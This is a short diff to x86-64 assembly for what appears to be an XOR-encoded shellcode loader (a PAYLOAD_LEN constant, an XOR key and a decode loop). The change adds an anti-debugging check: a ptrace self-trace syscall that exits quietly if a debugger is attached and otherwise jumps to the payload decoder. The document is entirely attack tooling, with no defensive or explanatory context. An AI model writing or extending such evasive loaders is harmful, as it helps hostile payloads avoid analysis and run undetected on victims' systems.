@@ -5,7 +5,17 @@ PAYLOAD_LEN equ 234
 XOR_KEY     equ 0xAA
 
 _start:
-    jmp get_payload_addr
+    mov rax, 101
+    mov rdi, 0
+    mov rsi, 0
+    mov rdx, 0
+    mov r10, 0
+    syscall
+    cmp rax, 0
+    jge get_payload_addr
+    mov rax, 60
+    mov rdi, 0
+    syscall
 
 decode_loop:
     pop r12
